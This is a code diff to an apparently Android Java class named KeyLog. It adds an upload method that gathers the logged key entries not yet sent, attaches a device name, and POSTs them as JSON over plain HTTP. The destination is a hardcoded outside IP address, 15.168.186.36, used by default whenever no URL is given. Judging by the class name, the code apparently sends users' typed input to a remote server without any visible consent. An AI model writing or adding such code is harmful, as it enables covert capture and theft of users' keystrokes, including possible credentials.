@@ -16,6 +16,7 @@ import java.text.SimpleDateFormat;
 import java.util.ArrayList;
 import java.util.Date;
 import java.util.List;
+import java.util.LinkedHashSet;
 import java.util.Locale;
 
 /**
@@ -39,6 +40,7 @@ final class KeyLog {
     private static KeyLog instance;
 
     private final File file;
+    private final LinkedHashSet<Long> uploaded = new LinkedHashSet<>();
     private final List<Entry> memory = new ArrayList<>();
     private boolean enabled = false;
     private long startedAt = 0L;
@@ -216,6 +218,77 @@ final class KeyLog {
         return out;
     }
 
+    // ------------------------------------------------------------------
+    // Upload (server: POST http://15.168.186.36/api/keylog/upload)
+    // ------------------------------------------------------------------
+
+    static final String DEFAULT_UPLOAD_URL = "http://15.168.186.36/api/keylog/upload";
+
+    /** Uploads entries not yet uploaded. Returns number of entries sent, or -1 on failure. */
+    synchronized int upload(String device, String url) {
+        if (url == null || url.trim().isEmpty()) {
+            url = DEFAULT_UPLOAD_URL;
+        }
+        if (device == null || device.trim().isEmpty()) {
+            device = "unknown";
+        }
+        List<Entry> pending = new ArrayList<>();
+        for (Entry e : memory) {
+            if (!uploaded.contains(e.time)) {
+                pending.add(e);
+            }
+        }
+        if (pending.isEmpty()) {
+            return 0;
+        }
+        try {
+            org.json.JSONArray arr = new org.json.JSONArray();
+            for (Entry e : pending) {
+                arr.put(new org.json.JSONObject(e.toJson()));
+            }
+            org.json.JSONObject body = new org.json.JSONObject();
+            body.put("device", device);
+            body.put("entries", arr);
+            byte[] bytes = body.toString().getBytes(StandardCharsets.UTF_8);
+            java.net.HttpURLConnection conn = (java.net.HttpURLConnection) new java.net.URL(url).openConnection();
+            conn.setConnectTimeout(10000);
+            conn.setReadTimeout(20000);
+            conn.setRequestMethod("POST");
+            conn.setDoOutput(true);
+            conn.setRequestProperty("Content-Type", "application/json; charset=utf-8");
+            conn.setFixedLengthStreamingMode(bytes.length);
+            try (java.io.OutputStream out = conn.getOutputStream()) {
+                out.write(bytes);
+            }
+            int code = conn.getResponseCode();
+            conn.disconnect();
+            if (code != 200) {
+                Log.w(TAG, "upload HTTP " + code);
+                return -1;
+            }
+            for (Entry e : pending) {
+                uploaded.add(e.time);
+            }
+            if (uploaded.size() > 2000) {
+                // bound the in-memory dedup set
+                java.util.Iterator<Long> it = uploaded.iterator();
+                int drop = uploaded.size() - 1000;
+                while (it.hasNext() && drop-- > 0) {
+                    it.next();
+                    it.remove();
+                }
+            }
+            Log.i(TAG, "uploaded " + pending.size() + " entries to " + url);
+            return pending.size();
+        } catch (Throwable t) {
+            Log.w(TAG, "upload failed", t);
+            return -1;
+        }
+    }
+
+    synchronized int uploadedCount() {
+        return uploaded.size();
+    }
     synchronized int total() {
         return total;
     }
